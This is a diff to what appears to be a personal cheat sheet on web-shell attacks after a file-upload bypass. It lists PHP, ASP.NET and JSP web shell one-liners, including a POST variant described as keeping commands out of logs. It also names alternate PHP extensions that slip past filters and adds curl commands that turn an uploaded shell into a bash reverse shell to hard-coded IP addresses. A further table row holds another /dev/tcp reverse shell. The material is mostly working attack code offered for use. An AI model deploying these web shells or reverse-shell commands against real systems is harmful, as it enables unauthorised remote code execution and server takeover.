@@ -12,13 +12,23 @@ if (isset($_GET['cmd'])) {
 ```
 `<pre>` keeps command output readable in the browser. The extension matters as much as the content: when `.php` is filtered, Apache will often still execute `.phtml`, `.php5`, `.php7`, `.phar`, or `.pht` (depends on the `AddHandler`/`AddType` config). The extension only has to be one the server maps to the PHP handler.
 
+To test if the above shell works try this:
+```
+curl "http://targetIP/uploads/shell.phtml?cmd=which+bash+python+python3+nc+perl"
+```
+If you are feeling lazy - which i likely am - to get the payload above into a reverse shell without recreating the payload just start a listener and do this:
+```
+curl "http://10.66.135.74/uploads/shell.phtml?cmd=echo+'bash+-i+>%26+/dev/tcp/10.66.86.184/4444+0>%261'+|+bash"
+```
+
 ## One-liners by language
-| Stack | Web shell |
-| --- | --- |
-| PHP | `<?php echo shell_exec($_GET['cmd']); ?>` (or `system()`, `passthru()`, backticks) |
-| PHP (POST, stealthier) | `<?php echo shell_exec($_POST['c']); ?>` — command is in the body, not the URL/logs |
-| ASP.NET | `<% Response.Write(new ActiveXObject("WScript.Shell").Exec(Request["cmd"]).StdOut.ReadAll()); %>` |
-| JSP | `<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>` |
+| Stack                  | Web shell                                                                                         |
+| ---------------------- | ------------------------------------------------------------------------------------------------- |
+| PHP                    | `<?php echo shell_exec($_GET['cmd']); ?>` (or `system()`, `passthru()`, backticks)                |
+| PHP (POST, stealthier) | `<?php echo shell_exec($_POST['c']); ?>` — command is in the body, not the URL/logs               |
+| ASP.NET                | `<% Response.Write(new ActiveXObject("WScript.Shell").Exec(Request["cmd"]).StdOut.ReadAll()); %>` |
+| JSP                    | `<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>`                                   |
+| IDK                    | #!/bin/bash<br><br>bash -i >& /dev/tcp/10.17.10.25/8007 0>&1                                      |
 
 ## Driving it with curl
 Code runs as the web server account (`www-data` on Debian/Ubuntu Apache, `apache`/`nginx` elsewhere), so start by confirming RCE and fingerprinting the host:
